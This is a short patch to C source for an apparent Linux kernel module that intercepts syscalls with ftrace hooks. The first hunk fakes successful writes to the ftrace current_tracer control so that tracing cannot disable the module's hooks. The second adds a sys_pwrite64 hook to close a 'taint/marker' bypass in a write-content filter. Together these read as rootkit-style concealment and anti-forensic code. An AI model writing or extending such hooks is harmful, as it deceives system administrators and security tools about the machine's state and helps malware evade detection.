@@ -1696,7 +1696,14 @@ static notrace int nch_write_kp(struct pt_regs *regs)
             regs->ax = (unsigned long)count;
             return NCH_HIDE_CUSTOM;
         }
-        if (is_ftrace || is_tracing || is_tracer)
+        if (is_tracer) {
+            /* Mirror the ftrace tier: fake a successful current_tracer write
+             * without letting ftrace self-disable while our IPMODIFY hooks
+             * are installed. */
+            regs->ax = (unsigned long)count;
+            return NCH_HIDE_CUSTOM;
+        }
+        if (is_ftrace || is_tracing)
             return 0;                /* passthrough: no ftrace-tier scrub */
     }
 
@@ -1978,6 +1985,10 @@ static struct ftrace_hook hooks[] = {
  * tee) stay gated empty (P6 phase 3, drop-only): docs/KPROBE_BACKEND.md. */
 static struct ftrace_hook hooks[] = {
     HOOK("sys_write", nch_write_kp, NULL),
+    /* sys_pwrite64(fd, buf, count, pos) has the same first three C-ABI
+     * arguments as sys_write, so the INT3-safe content filter applies
+     * unchanged (closes the <4.17 pwrite64 taint/marker bypass). */
+    HOOK("sys_pwrite64", nch_write_kp, NULL),
 
     HOOK("sys_writev",   nch_writev_kp, NULL),
     HOOK("sys_pwritev",  nch_writev_kp, NULL),
